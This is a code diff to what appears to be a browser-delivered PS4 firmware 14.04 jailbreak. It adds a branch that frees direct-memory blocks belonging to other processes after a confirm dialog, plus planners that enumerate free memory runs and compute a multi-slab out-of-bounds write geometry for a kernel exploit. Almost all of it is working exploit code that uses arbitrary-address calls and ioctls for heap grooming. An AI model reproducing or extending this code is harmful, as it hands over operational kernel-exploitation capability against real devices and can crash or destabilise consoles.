@@ -340,6 +340,22 @@
   function E(){ var qq = callAddr(e); return p.read4(new int64(qq.lo, qq.hi))|0; }
   function h32(v){ return "0x" + (v >>> 0).toString(16); }
   function hx(hi,lo){ return "0x"+(hi>>>0).toString(16)+("00000000"+(lo>>>0).toString(16)).slice(-8); }
+  var PRO_DMEM_MANUAL_REQUESTED = false, PRO_DMEM_MANUAL = false, _proDmemDeclined = false;
+  try {
+    var _dmemQuery = window.__gr1404Query || location.search || location.hash.slice(1) || "";
+    var _dmemParams = new URLSearchParams(_dmemQuery);
+    PRO_DMEM_MANUAL_REQUESTED = _dmemParams.get("pro_dmem_manual") === "1";
+    var _dmemFw = /PlayStation\s+4[\/ ](\d+)\.(\d+)/.exec(navigator.userAgent || "");
+    // Opt-in only via URL (?pro_dmem_manual=1). No UI change: the normal
+    // GoldHEN/HEN path never sets this param, so this branch stays dormant.
+    // model=pro is accepted if present but not required (this host has no
+    // model selector); the branch still requires FW 14.04 and, below, a
+    // missing prime window plus a free gate bit before touching anything.
+    PRO_DMEM_MANUAL = PRO_DMEM_MANUAL_REQUESTED
+      && !!_dmemFw && _dmemFw[1] === "14" && parseInt(_dmemFw[2], 16) === 4;
+  } catch (_dmemParamErr) { }
+  if (PRO_DMEM_MANUAL_REQUESTED && !PRO_DMEM_MANUAL)
+    CK("PRO-DMEM-MANUAL-SKIP", "requires browser firmware 14.04; no foreign memory touched");
   function veneerAt(rva){
     var a = libkernelBase.add32(rva>>>0), v = p.read8(a);
     if ((v.low & 0x00ffffff) !== 0xc0c748 || (v.hi >>> 24) !== 0x49) return null;
@@ -394,6 +410,149 @@
     var a = paOf(J);
     var z = dq(a.lo, a.hi, (a.lo + 0x10000) >>> 0, a.hi, 0x10000);
     return (z.rc === 0) && (z.blk === J);
+  }
+
+  // PS4 Pro 14.04 DMEM recovery, armed automatically on 14.04 (the loader
+  // injects pro_dmem_manual=1; pass pro_dmem_manual=0 to opt out). The DMEM
+  // map itself detects the console model: the browser user agent is identical
+  // on Fat/Slim/Pro, but a standard map always has >=12 free blocks in
+  // q=0x41 (the proven prime window) and then this branch skips silently.
+  // Only on a Pro-style map (the 260..304 MiB prime window is consumed by
+  // other processes) does it consider releasing foreign blocks -- and then
+  // only after the user accepts one on-console confirm dialog. Declining the
+  // dialog frees nothing and simply continues with the normal plan search.
+  // Every candidate block must be non-free with no owner record for this
+  // WebProcess; each 64 KiB release is checked live before another is
+  // attempted. Capped at one 12-block prime window (768 KiB); halts on any
+  // mismatch once a release has started.
+  if (PRO_DMEM_MANUAL) {
+    var _manualGateBits = [];
+    for (var _mgb = 1; _mgb <= 53; _mgb++)
+      if (jFree(0x1800 * 64 + _mgb)) _manualGateBits.push(_mgb);
+    if (!_manualGateBits.length) {
+      CK("PRO-DMEM-MANUAL-SKIP", "gate qword 0x1800 has no free supported bit; no memory released");
+    } else {
+      var _manualFree = [], _manualOwnerMissing = [], _manualPrimeMax = 0;
+      for (var _mb = 0; _mb < 64; _mb++)
+        _manualFree[_mb] = jFree(0x1040 + _mb);
+      for (var _ms = 0; _ms < 64; _ms++) {
+        var _mc = 0;
+        while (_ms + _mc < 64 && _manualFree[_ms + _mc]) _mc++;
+        if (_mc > _manualPrimeMax) _manualPrimeMax = _mc;
+      }
+      if (_manualPrimeMax >= 12) {
+        // Standard Fat/Slim map: the normal plan search owns q=0x41 and this
+        // whole branch stays silent -- no owner queries, no dialog, no writes.
+        CK("PRO-DMEM-MANUAL-SKIP", "q=0x41 already has " + _manualPrimeMax
+           + " consecutive free blocks (standard map, not Pro layout); no memory touched");
+      } else {
+        for (var _mb2 = 0; _mb2 < 64; _mb2++) {
+          _manualOwnerMissing[_mb2] = false;
+          if (_manualFree[_mb2]) continue;
+          Q.u8.fill(0);
+          var _ownerPa = paOf(0x1040 + _mb2);
+          Q.dv.setUint32(0, _ownerPa.lo, true);
+          Q.dv.setUint32(4, _ownerPa.hi, true);
+          var _ownerRc = callAddr(WANT[54].addr, dfd, 0xC0208004, Q.addr).i32|0;
+          var _ownerErr = _ownerRc === 0 ? 0 : E();
+          _manualOwnerMissing[_mb2] = _ownerRc === -1 && _ownerErr === 2;
+        }
+        var _manualBestStart = -1, _manualBestBlocks = null;
+        for (var _mstart = 0; _mstart <= 52; _mstart++) {
+          var _mrelease = [], _mok = true;
+          for (var _mi = 0; _mi < 12; _mi++) {
+            var _midx = _mstart + _mi;
+            if (_manualFree[_midx]) continue;
+            if (!_manualOwnerMissing[_midx]) { _mok = false; break; }
+            _mrelease.push(0x1040 + _midx);
+          }
+          if (_mok && _mrelease.length > 0
+              && (_manualBestBlocks === null || _mrelease.length < _manualBestBlocks.length)) {
+            _manualBestStart = _mstart;
+            _manualBestBlocks = _mrelease;
+          }
+        }
+        if (_manualBestStart < 0 || !_manualBestBlocks) {
+          CK("PRO-DMEM-MANUAL-SKIP", "no 12-block window has a safe owner-query result; no memory released");
+        } else {
+          var _manualStartBlk = 0x1040 + _manualBestStart;
+          var _manualEndBlk = _manualStartBlk + 12;
+          var _manualStartPa = paOf(_manualStartBlk), _manualEndPa = paOf(_manualEndBlk);
+          var _manualBytes = _manualBestBlocks.length * 0x10000;
+          CK("PRO-DMEM-MANUAL-READY", "candidate " + hx(_manualStartPa.hi, _manualStartPa.lo)
+             + ".." + hx(_manualEndPa.hi, _manualEndPa.lo) + "; release pages="
+             + _manualBestBlocks.length + "/12; max=768 KiB; gate bits=" + _manualGateBits.length);
+          var _manualAccepted = false;
+          try {
+            _manualAccepted = typeof window.confirm === "function" && window.confirm(
+              "PS4 PRO 14.04 DMEM TEST\n\n"
+              + "This looks like a PS4 Pro DMEM layout: the map has fewer than "
+              + "12 consecutive free blocks in q=0x41, so the jailbreak cannot "
+              + "start as-is. The test will try to free "
+              + _manualBestBlocks.length + " 64 KiB blocks "
+              + "(" + Math.floor(_manualBytes / 1024) + " KiB) in the range "
+              + hx(_manualStartPa.hi, _manualStartPa.lo) + " .. "
+              + hx(_manualEndPa.hi, _manualEndPa.lo) + ".\n\n"
+              + "These blocks are occupied with no browser-process owner record; "
+              + "they may belong to the video decoder or another process. Video may "
+              + "stop and the browser/XMB may hang. If the release succeeds, the "
+              + "jailbreak chain will continue automatically only after map checks. "
+              + "You may need to restart the console.\n\n"
+              + "Press OK to run the test? Cancel continues without freeing memory."
+            );
+          } catch (_manualConfirmErr) { _manualAccepted = false; }
+          if (!_manualAccepted) {
+            // Declining is not fatal: nothing was freed, so the normal plan
+            // search below still runs and may yet find a fallback plan.
+            CK("PRO-DMEM-MANUAL-CANCEL", "user declined; no foreign memory released; continuing with the normal plan search");
+            _proDmemDeclined = true;
+          } else {
+            // Revalidate the whole proposed span before the first write.
+            var _manualValidated = true, _manualNowBlocks = [];
+            for (var _mv = 0; _mv < _manualBestBlocks.length; _mv++) {
+              var _mvBlk = _manualBestBlocks[_mv];
+              if (jFree(_mvBlk)) continue;
+              Q.u8.fill(0);
+              var _mvPa = paOf(_mvBlk);
+              Q.dv.setUint32(0, _mvPa.lo, true);
+              Q.dv.setUint32(4, _mvPa.hi, true);
+              var _mvRc = callAddr(WANT[54].addr, dfd, 0xC0208004, Q.addr).i32|0;
+              var _mvErr = _mvRc === 0 ? 0 : E();
+              if (_mvRc !== -1 || _mvErr !== 2) { _manualValidated = false; break; }
+              _manualNowBlocks.push(_mvBlk);
+            }
+            if (!_manualValidated || !_manualNowBlocks.length) {
+              CK("PRO-DMEM-MANUAL-HALT", "target changed during confirmation; no release attempted; kernel stage skipped");
+              r.HALTED = "DMEM map changed: no memory freed, kernel chain stopped";
+              callAddr(WANT[6].addr, dfd);
+              return r;
+            } else {
+              for (var _mr = 0; _mr < _manualNowBlocks.length; _mr++) {
+                var _mrBlk = _manualNowBlocks[_mr], _mrPa = paOf(_mrBlk);
+                Q.u8.fill(0);
+                Q.dv.setUint32(0, _mrPa.lo, true);
+                Q.dv.setUint32(4, _mrPa.hi, true);
+                Q.dv.setUint32(8, 0x10000, true);
+                var _releaseRc = callAddr(WANT[54].addr, dfd, 0x80108015, Q.addr).i32|0;
+                var _releaseErr = _releaseRc === 0 ? 0 : E();
+                if (_releaseRc !== 0 || !jFree(_mrBlk)) {
+                  CK("PRO-DMEM-MANUAL-HALT", "release/check failed at block " + h32(_mrBlk)
+                     + " rc=" + _releaseRc + " errno=" + _releaseErr
+                     + "; stop before pools/kernel writes; restart console before retry");
+                  r.HALTED = "manual Pro DMEM test failed; restart console before retry";
+                  callAddr(WANT[6].addr, dfd);
+                  return r;
+                }
+                CK("PRO-DMEM-MANUAL-RELEASED", "block " + h32(_mrBlk)
+                   + " address=" + hx(_mrPa.hi, _mrPa.lo) + " size=64 KiB; verified free");
+              }
+              CK("PRO-DMEM-MANUAL-DONE", _manualNowBlocks.length
+                 + " blocks verified free; continue with fresh read-only map enumeration");
+            }
+          }
+        }
+      }
+    }
   }
 
   // ===== 0xC0208016 RETURNS THE *LARGEST* FREE RUN, NOT THE FIRST ========
@@ -495,6 +654,104 @@
       if (b >= RUNS[rj].lo && (b + n) <= (RUNS[rj].lo + RUNS[rj].n)) return true;
     return false;
   }
+  // Gate-region free map for the extended (Pro) planner. The old code asked
+  // ONE ioctl for the largest free run in 0x60000..0x300000, which on a PS4
+  // Pro returned 0x60000+704 and hid every other free run. Enumerate the whole
+  // STRUCTURAL gate range instead: Jg = (0x17BF+q)*64 + bit with q in
+  // 0x001..0xFFF (q is capped at 0xFFF by V's bitmap-A leaf object, 0x70..0x8070),
+  // bit 1..53, i.e. 0x5F001 (q=1) through 0x9EFB5 (q=0xFFF, bit 53). Runs are
+  // found with the same largest-first bisection proven for the low DMEM map,
+  // and only when the primary search fails (so working Fat/Slim boots pay
+  // zero extra ioctls).
+  var GATE_RUNS = null;
+  function gateRuns(){
+    if (GATE_RUNS !== null) return GATE_RUNS;
+    GATE_RUNS = [];
+    var WLg = [[0x5F000, 0x9EFC0]], guardg = 0;
+    while (WLg.length > 0 && guardg < 600 && GATE_RUNS.length < 128) {
+      guardg++;
+      var sg = WLg.pop();
+      if (sg[1] - sg[0] < 1) continue;
+      var sAg = paOf(sg[0]), eAg = paOf(sg[1]);
+      var qg = dq(sAg.lo, sAg.hi, eAg.lo, eAg.hi, 0x10000);
+      if (qg.rc !== 0 || qg.nblk === 0) continue;
+      if (qg.blk < sg[0] || (qg.blk + qg.nblk) > sg[1]) continue;
+      GATE_RUNS.push({ lo: qg.blk, n: qg.nblk, hi: qg.blk + qg.nblk - 1 });
+      WLg.push([sg[0], qg.blk]);
+      WLg.push([qg.blk + qg.nblk, sg[1]]);
+    }
+    GATE_RUNS.sort(function(a, b){ return a.lo - b.lo; });
+    r.E_gate_runs = { range: [h32(0x5F000), h32(0x9EFBF)], ioctls: guardg,
+      n_runs: GATE_RUNS.length, runs: GATE_RUNS.map(function(x){
+        return { blk: h32(x.lo), nblk: x.n }; }),
+      truncated: GATE_RUNS.length >= 128 || guardg >= 600 };
+    CK("GATE-RUNS", GATE_RUNS.length + " runs in 0x5f000..0x9efbf: "
+       + GATE_RUNS.map(function(x){ return h32(x.lo) + "+" + x.n; }).join(" "));
+    return GATE_RUNS;
+  }
+  function gateFree(b){
+    var gr = gateRuns();
+    for (var gi = 0; gi < gr.length; gi++)
+      if (b >= gr[gi].lo && b <= gr[gi].hi) return true;
+    return false;
+  }
+  // ---- MULTI-SLAB GATE GEOMETRY (Pro fallback) --------------------------
+  // A's OOB leaf write lands on V's bitmap-A leaf qword q only when the
+  // distance from A to V is k * 0x14000 (k = SLABS), with k-1 dummy pools
+  // kept open between A and V. Then W is still opened right after V, so
+  // W == V+0x14000 and the V->W triple/655 path is unchanged.
+  //     idxA = k*0x2800 - 0x1041 + q
+  //     Jg   = idxA*64 + (bo+1) = Z + (0xA0000*k - 0x41040 + 1)
+  // For k=1 this reduces to the proven Jg = Z + 0x5EFC1. On a Pro boot the
+  // low free runs (0x43..0x5f, 0x1ae0..0x253f) make k=1 Jg land outside the
+  // measured gate run 0x60000..0x602bf; k=2..5 translate the same Z into
+  // higher block windows (up to the 0x300000 = 192 GiB DMEM ceiling), where
+  // single free blocks can still exist. Only read-only bisection is used;
+  // the same live jFree confirmation guards every chosen plan.
+  var MAX_SLABS = 5, BLK_MAX = 0x300000;
+  var GATE_RUNS_K = {};
+  function slabOffK(k){ return ((0xA0000 * k) - 0x41040 + 1) >>> 0; }
+  function gateRunsK(k){
+    if (GATE_RUNS_K[k]) return GATE_RUNS_K[k];
+    var off = slabOffK(k), res = [], WLk = [], guardk = 0;
+    for (var riK = 0; riK < RUNS.length; riK++) {
+      var loJ = RUNS[riK].lo + off;
+      var hiJ = RUNS[riK].lo + RUNS[riK].n + off;   // exclusive
+      if (loJ < 0 || hiJ <= loJ) continue;
+      if (hiJ > BLK_MAX) hiJ = BLK_MAX;
+      if (loJ >= hiJ) continue;
+      WLk.push([loJ, hiJ]);
+    }
+    while (WLk.length > 0 && guardk < 300 && res.length < 128) {
+      guardk++;
+      var sk = WLk.pop();
+      if (sk[1] - sk[0] < 1) continue;
+      var sAk = paOf(sk[0]), eAk = paOf(sk[1]);
+      var qk = dq(sAk.lo, sAk.hi, eAk.lo, eAk.hi, 0x10000);
+      if (qk.rc !== 0 || qk.nblk === 0) continue;
+      if (qk.blk < sk[0] || (qk.blk + qk.nblk) > sk[1]) continue;
+      res.push({ lo: qk.blk, n: qk.nblk, hi: qk.blk + qk.nblk - 1 });
+      WLk.push([sk[0], qk.blk]);
+      WLk.push([qk.blk + qk.nblk, sk[1]]);
+    }
+    res.sort(function(a, b){ return a.lo - b.lo; });
+    GATE_RUNS_K[k] = res;
+    r["E_gate_runs_k" + k] = { offset: h32(off), ioctls: guardk,
+      n_runs: res.length,
+      runs: res.map(function(x){ return { blk: h32(x.lo), nblk: x.n }; }),
+      truncated: res.length >= 128 || guardk >= 300 };
+    CK("GATE-RUNS-K", "k=" + k + " off=" + h32(off) + " " + res.length
+       + " runs: " + (res.length ? res.slice(0, 12).map(function(x){
+           return h32(x.lo) + "+" + x.n; }).join(" ")
+           + (res.length > 12 ? ",+" : "") : "none"));
+    return res;
+  }
+  function gateFreeK(k, b){
+    var grk = gateRunsK(k);
+    for (var gik = 0; gik < grk.length; gik++)
+      if (b >= grk[gik].lo && b <= grk[gik].hi) return true;
+    return false;
+  }
 
   // ======= THE SWEEP SIZE IS ADAPTIVE, SO A REBOOT IS NEVER WASTED ========
   // Fire AA needs NEED consecutive free blocks, and NEED grows with the sweep:
@@ -565,7 +822,7 @@
     callAddr(WANT[6].addr, dfd);
     r.HALTED = "gate region cannot host any q -- NOTHING fired"; return r; }
   var NP = 1, IDX_CEIL = 0x17BF + Q_HI, IDX_FLOOR = 0x17BF + Q_LO;
-  var q = -1, Z = -1, ORD0 = -1;
+  var q = -1, Z = -1, ORD0 = -1, SLABS = 1;
   var NEED = -1, NORD = -1, NFORGE_PLAN = -1, NDESC_PLAN = -1;
   var KMIN_FORGE = -1, KMAX_FORGE = -1, _kmaxF = -1, FB_LOG2 = -1, DESC_FB = 0;
   var _leaf0 = {}, _lv10 = {}, _lv20 = {}, NSWEEP = 0;
@@ -752,6 +1009,104 @@
         if (Z < 0) r.E_search.tried.push(h32(zc));
       }
     }
+    // ---- EXTENDED / PRO FALLBACK --------------------------------------
+    // The primary search above only offers q inside Q_LO..Q_HI derived from
+    // the single largest free gate run, and requires the gate block inside
+    // that run. A PS4 Pro boot reported free runs 0x43+29 and 0x1ae0+2656 on
+    // the low map and one gate run 0x60000..0x602bf: prime blocks for the
+    // proven-safe q window 0x41..0x7f DO exist (q=0x6b..0x7f, blocks
+    // 0x1ae0..0x1fff) but their Jg lands at 0x60a81..0x60fb5, outside the
+    // largest run. So only when the primary search found nothing, enumerate
+    // ALL gate runs in 0x5f000..0x63000 and search the real free map, trying
+    // the proven-safe q window first, then the structurally safe extended
+    // q 0x01..0x40 / 0x80..0xff. Every chosen plan still goes through the
+    // same live jFree confirmation and the same assertion gate below.
+    var _fbMode = null;
+    if (Z < 0) {
+      gateRuns();
+      var _fbSearch = function(qLoF, qHiF, tier, kSlab){
+        for (var qf = qLoF; qf <= qHiF && Z < 0; qf++) {
+          var qBaseF = qf * 64;
+          for (var rf = 0; rf < RUNS.length && Z < 0; rf++) {
+            var rloF = RUNS[rf].lo, rhiF = RUNS[rf].lo + RUNS[rf].n - 1;
+            var bLoF = Math.max(0, Math.max(rloF - qBaseF, R0 - qBaseF));
+            var bHiF = Math.min(52, rhiF - 11 - qBaseF);
+            for (var bf = bLoF; bf <= bHiF && Z < 0; bf++) {
+              var zf = qBaseF + bf;
+              if (!rFree(zf, 12)) continue;
+              var jgf = (((0x2800 * kSlab - 0x1041 + qf) * 64) + bf + 1) >>> 0;
+              if (jgf >= BLK_MAX) continue;
+              if (kSlab === 1) {
+                if (!gateFree(jgf)) continue;
+              } else {
+                if (!gateFreeK(kSlab, jgf)) continue;
+              }
+              if (!jFree(jgf)) continue;
+              var PWLf = Q_LO * 64, PWHf = Q_HI * 64 + 63;
+              var candRawF = [];
+              for (var crf = 0; crf < RUNS.length; crf++) {
+                candRawF.push(RUNS[crf].lo);
+                if (RUNS[crf].n > NEED)
+                  candRawF.push(RUNS[crf].lo + RUNS[crf].n - NEED);
+              }
+              candRawF.push(qf * 64 + 64);
+              var candF = [], candLateF = [];
+              for (var c1f = 0; c1f < candRawF.length; c1f++) {
+                var cvf = candRawF[c1f];
+                if (cvf < 0) continue;
+                var cvsF = (cvf < R0) ? R0 : cvf;
+                if ((cvsF + NEED) <= PWLf || cvsF > PWHf) candF.push(cvf);
+                else candLateF.push(cvf);
+              }
+              for (var c2f = 0; c2f < candLateF.length; c2f++)
+                candF.push(candLateF[c2f]);
+              for (var cif = 0; cif < candF.length && Z < 0; cif++) {
+                var o0f = candF[cif];
+                if (o0f < 0) continue;
+                if (o0f < R0) o0f = R0;
+                if (!((o0f + NEED) <= zf || o0f > (zf + 11))) continue;
+                if (!rFree(o0f, NEED)) continue;
+                r.E_search.chosen = { q: h32(qf), Z: h32(zf), bit_off: bf,
+                  ORD0: h32(o0f), Vord_end: h32(o0f + NORD - 1),
+                  Jw: h32(o0f + NORD), prime_bit: (zf + 9) & 63,
+                  oob_bit: (zf + 1) & 63, Jgate: h32(jgf),
+                  slabs: kSlab, tier: tier,
+                  from: ((o0f + NEED) <= PWLf || o0f > PWHf)
+                    ? ("fallback " + tier + " outside original prime window")
+                    : ("fallback " + tier + " inside original prime window") };
+                q = qf; Z = zf; ORD0 = o0f; _fbMode = tier; SLABS = kSlab;
+              }
+            }
+          }
+        }
+      };
+      _fbSearch(0x41, 0x7F, "q0x41-0x7f", 1);
+      if (Z < 0) {
+        _fbSearch(0x01, 0x40, "q0x01-0x40", 1);
+        if (Z < 0) _fbSearch(0x80, 0xFFF, "q0x80-0xfff", 1);
+      }
+      // Pro fallback: if no k=1 gate block is free, try k=2..5 slabs
+      // (k-1 dummy pools between A and V, kept open). Same q/bo/ORD0 rules,
+      // same live jFree confirmation; only the gate translation changes.
+      if (Z < 0) {
+        for (var kF = 2; kF <= MAX_SLABS && Z < 0; kF++) {
+          gateRunsK(kF);
+          _fbSearch(0x41, 0x7F, "k" + kF + "-q0x41-0x7f", kF);
+          if (Z < 0) {
+            _fbSearch(0x01, 0x40, "k" + kF + "-q0x01-0x40", kF);
+            if (Z < 0)
+              _fbSearch(0x80, 0xFFF, "k" + kF + "-q0x80-0xfff", kF);
+          }
+        }
+      }
+      if (Z >= 0) {
+        r.E_search.mode = "fallback-" + _fbMode;
+        if (SLABS > 1) r.E_search.slabs = SLABS;
+        CK("PLAN-FALLBACK", "q=" + h32(q) + " Z=" + h32(Z) + " ORD0="
+           + h32(ORD0) + " Jgate=" + r.E_search.chosen.Jgate
+           + " slabs=" + SLABS + " tier=" + _fbMode);
+      }
+    }
     PLANTRY.push({ nsweep: NSWEEP, spacing: h32(SPACING),
       spacing_mib: SPACING / 1048576, descstep: DESCSTEP,
       need: NEED, nord: NORD, ndesc: NDESC_PLAN, kmax: KMAX_FORGE,
@@ -763,6 +1118,142 @@
       fits: Z >= 0 });
   }
   r.E_plan_tries = PLANTRY;
+  // ---- WHY NO PLAN, IN TERMS OF THE DEVICE'S OWN MAP ------------------
+  // The gate plants bit (Z+1)&63 of V's bitmap-A leaf q, and the block it
+  // imports lives in qword 0x17BF+q. So a plan exists iff some q in
+  // 1..0xFFF has >=12 free blocks in qword q (prime) AND a free block in
+  // qword 0x17BF+q (gate). Report both sides when the exhaustive search
+  // finds nothing: on a PS4 Pro with a starved low DMEM map the two sets can
+  // be disjoint, in which case NO geometry exists for this boot and the
+  // honest answer is a reboot (or closing the game), not a different offset.
+  if (Z < 0) {
+    var _pq = [], _gq = [], _served = [], _hit = [];
+    for (var _ri = 0; _ri < RUNS.length; _ri++) {
+      var _rl = RUNS[_ri].lo, _rh = RUNS[_ri].lo + RUNS[_ri].n - 1;
+      for (var _qi = Math.floor(_rl / 64);
+           _qi <= Math.floor(_rh / 64) && _qi <= 0xFFF; _qi++) {
+        if (_qi < 1) continue;
+        var _qb2 = _qi * 64;
+        var _l2 = Math.max(_rl, _qb2), _h2 = Math.min(_rh, _qb2 + 63);
+        if ((_h2 - _l2 + 1) >= 12 && _pq.indexOf(_qi) < 0) _pq.push(_qi);
+      }
+    }
+    var _gr = gateRuns();
+    for (var _gi = 0; _gi < _gr.length; _gi++) {
+      var _gq0 = Math.floor(_gr[_gi].lo / 64);
+      var _gq1 = Math.floor(_gr[_gi].hi / 64);
+      for (var _g2 = _gq0; _g2 <= _gq1; _g2++)
+        if (_gq.indexOf(_g2) < 0) _gq.push(_g2);
+    }
+    for (var _s = 0; _s < _gq.length; _s++) {
+      var _qq = _gq[_s] - 0x17BF;
+      if (_qq >= 1 && _qq <= 0xFFF && _served.indexOf(_qq) < 0) _served.push(_qq);
+    }
+    for (var _h = 0; _h < _pq.length; _h++)
+      if (_served.indexOf(_pq[_h]) >= 0) _hit.push(_pq[_h]);
+    var _fmtQ = function(a){
+      if (!a.length) return "none";
+      a.sort(function(x, y){ return x - y; });
+      var out = [], s0 = a[0], pr = a[0];
+      for (var i2 = 1; i2 < a.length; i2++) {
+        if (a[i2] === pr + 1) { pr = a[i2]; continue; }
+        out.push(s0 === pr ? h32(s0) : h32(s0) + ".." + h32(pr));
+        s0 = pr = a[i2];
+      }
+      out.push(s0 === pr ? h32(s0) : h32(s0) + ".." + h32(pr));
+      return out.slice(0, 12).join(",") + (out.length > 12 ? ",+" + (out.length - 12) : "");
+    };
+    r.E_plan_impossible = { prime_qwords: _fmtQ(_pq.slice()), gate_qwords: _fmtQ(_gq.slice()),
+      gate_serves_prime_qwords: _fmtQ(_served.slice()), intersection: _fmtQ(_hit.slice()),
+      note: "prime qword q needs >=12 free blocks, gate block is in qword 0x17BF+q; "
+          + "no q satisfies both on this boot's DMEM map -- reboot or close the "
+          + "running game/app to get a different map" };
+    CK("PLAN-NONE", "prime qwords " + r.E_plan_impossible.prime_qwords
+       + "; gate qwords " + r.E_plan_impossible.gate_qwords
+       + " -> serve " + r.E_plan_impossible.gate_serves_prime_qwords
+       + "; intersection " + r.E_plan_impossible.intersection
+       + " -- no valid q on this DMEM map, reboot/close the game");
+
+    // ---- PRO GEOMETRY DIAGNOSTIC (read-only; never arms a plan) --------
+    // For prime leaf q and a free gate qword g, the OOB leaf lands correctly
+    // only when A->V = 0x8208 + 8*(g-q). A blockpool object is 0x10480 bytes,
+    // rounded to a 0x14000 KVA allocation; its base is 0x4000-page aligned.
+    // This checks the actual distance demanded by this boot's map against
+    // those allocator constraints, rather than trying an unsafe guessed idx.
+    var _geom = { prime_qwords: _fmtQ(_pq.slice()), gate_qwords: _fmtQ(_gq.slice()),
+      min_A_to_V: h32(0x14000), page_alignment: h32(0x4000),
+      exact_page_aligned: [], supported_pool_strides: [], nearest: null };
+    var _dMin = 0x7FFFFFFF, _dMax = 0, _nearErr = 0x7FFFFFFF;
+    for (var _gqi = 0; _gqi < _gq.length; _gqi++) {
+      for (var _pqi = 0; _pqi < _pq.length; _pqi++) {
+        var _gval = _gq[_gqi], _pval = _pq[_pqi];
+        var _needD = 0x8208 + 8 * (_gval - _pval);
+        if (_needD < _dMin) _dMin = _needD;
+        if (_needD > _dMax) _dMax = _needD;
+        if (_needD >= 0x14000 && (_needD % 0x4000) === 0) {
+          _geom.exact_page_aligned.push({ q: h32(_pval), gate_qword: h32(_gval),
+            A_to_V: h32(_needD) });
+          if ((_needD % 0x14000) === 0 && _needD <= 0x14000 * MAX_SLABS)
+            _geom.supported_pool_strides.push({ q: h32(_pval), gate_qword: h32(_gval),
+              slabs: _needD / 0x14000, A_to_V: h32(_needD) });
+        }
+        var _floorD = Math.floor(_needD / 0x4000) * 0x4000;
+        var _ceilD = Math.ceil(_needD / 0x4000) * 0x4000;
+        var _legalDs = [Math.max(0x14000, _floorD), Math.max(0x14000, _ceilD)];
+        for (var _di = 0; _di < _legalDs.length; _di++) {
+          var _errD = Math.abs(_legalDs[_di] - _needD);
+          if (_errD < _nearErr) {
+            _nearErr = _errD;
+            _geom.nearest = { q: h32(_pval), gate_qword: h32(_gval),
+              required_A_to_V: h32(_needD), nearest_page_aligned: h32(_legalDs[_di]),
+              delta: h32(_errD) };
+          }
+        }
+      }
+    }
+    _geom.required_A_to_V_range = _dMin === 0x7FFFFFFF ? null
+      : [h32(_dMin), h32(_dMax)];
+    _geom.has_page_aligned_geometry = _geom.exact_page_aligned.length > 0;
+    _geom.has_current_pool_geometry = _geom.supported_pool_strides.length > 0;
+    // Reference candidate from the 14.04 DMEM report. q=0x41 maps to the
+    // 0x1040..0x107f free-map blocks, while gate qword 0x1800 maps to
+    // 0x60000..0x6003f. This pair needs exactly one current pool stride;
+    // report only whether the live free map supplies its required blocks.
+    // This is read-only: it never releases or reallocates another process's
+    // direct memory, and it does not arm a plan.
+    var _refPrimeLo = 0x41 * 64, _refPrimeHi = _refPrimeLo + 64;
+    var _refPrimeMax = 0;
+    for (var _rpi = 0; _rpi < RUNS.length; _rpi++) {
+      var _rplo = Math.max(_refPrimeLo, RUNS[_rpi].lo);
+      var _rphi = Math.min(_refPrimeHi, RUNS[_rpi].lo + RUNS[_rpi].n);
+      if (_rphi - _rplo > _refPrimeMax) _refPrimeMax = _rphi - _rplo;
+    }
+    var _refGateBits = [];
+    for (var _rbit = 1; _rbit <= 53; _rbit++)
+      if (gateFree(0x1800 * 64 + _rbit)) _refGateBits.push(_rbit);
+    _geom.reference_candidate = {
+      prime_qword: h32(0x41), prime_block_range: h32(_refPrimeLo) + ".." + h32(_refPrimeHi - 1),
+      prime_max_consecutive_free: _refPrimeMax, prime_needed: 12,
+      gate_qword: h32(0x1800), gate_free_bit_count: _refGateBits.length,
+      gate_free_bits: _refGateBits.slice(0, 12), gate_bits_truncated: _refGateBits.length > 12,
+      required_A_to_V: h32(0x8208 + 8 * (0x1800 - 0x41)),
+      matches_current_pool_stride: (0x8208 + 8 * (0x1800 - 0x41)) === 0x14000,
+      map_candidate: _refPrimeMax >= 12 && _refGateBits.length > 0
+    };
+    r.E_pro_geometry = _geom;
+    CK("PRO-GEOMETRY", "required A->V="
+       + (_geom.required_A_to_V_range ? _geom.required_A_to_V_range.join("..") : "none")
+       + "; min=0x14000 page=0x4000; exact page-aligned="
+       + _geom.exact_page_aligned.length + "; supported pool strides="
+       + _geom.supported_pool_strides.length + "; nearest="
+       + (_geom.nearest ? ("q=" + _geom.nearest.q + " gate=" + _geom.nearest.gate_qword
+          + " need=" + _geom.nearest.required_A_to_V
+          + " aligned=" + _geom.nearest.nearest_page_aligned
+          + " delta=" + _geom.nearest.delta) : "none")
+       + "; reference q=0x41/gate=0x1800 prime=" + _refPrimeMax + "/12"
+       + " gate-bits=" + _refGateBits.length + " stride=0x14000"
+       + " map-candidate=" + (_geom.reference_candidate.map_candidate ? "yes" : "no"));
+  }
   // ---- and now confirm the winner LIVE, the same ioctl count the proven
   // fires already ran: the enumerated runs decided the search, the device
   // decides the plan.
@@ -774,7 +1265,7 @@
     if (!jFree(ORD0 + fo)) liveOK = false;
   r.E_live_free_confirm = liveOK;
   if (!liveOK) { q = -1; Z = -1; ORD0 = -1; }
-  var idxA = Z < 0 ? -1 : (0x17BF + q) >>> 0;
+  var idxA = Z < 0 ? -1 : ((0x2800 * SLABS - 0x1041 + q) >>> 0);
 
   // ===== THE GATE BLOCK IS PART OF THE PLAN, NOT AN AFTERTHOUGHT ==========
   // Fire AD halted on f7_any_gate with every other assertion green. The gate
@@ -800,7 +1291,11 @@
       if (!((ORD0 + NEED) <= zc2 || ORD0 > (zc2 + 11))) continue; // no overlap
       if (!rFree(zc2, 12)) continue;
       var jg2 = (idxA * 64 + ((zc2 + 1) & 63)) >>> 0;
-      if (GRUN !== null && (jg2 < GRUN.lo || jg2 > GRUN.hi)) continue;
+      if (SLABS > 1) {
+        if (!gateFreeK(SLABS, jg2)) continue;
+      } else if (r.E_search.mode) {
+        if (!gateFree(jg2)) continue;
+      } else if (GRUN !== null && (jg2 < GRUN.lo || jg2 > GRUN.hi)) continue;
       var gf2 = jFree(jg2);
       r.E_gate_search.n_tried++;
       if (r.E_gate_search.tried.length < 64)
@@ -874,15 +1369,17 @@
   r.E_plan = {
     free_runs: runs, R0: h32(R0), run_blocks: RN,
     q: Z < 0 ? null : h32(q), Z: Z < 0 ? null : h32(Z),
-    idxA: Z < 0 ? null : h32(idxA),
+    idxA: Z < 0 ? null : h32(idxA), slabs: SLABS,
     q_window: h32(Q_LO) + ".." + h32(Q_HI) + " (derived: idxA>>6 == 0x60 keeps "
               + "the gate's lvl1 at A+0x10578, and q>>6 == 1 keeps V's bitmap-A "
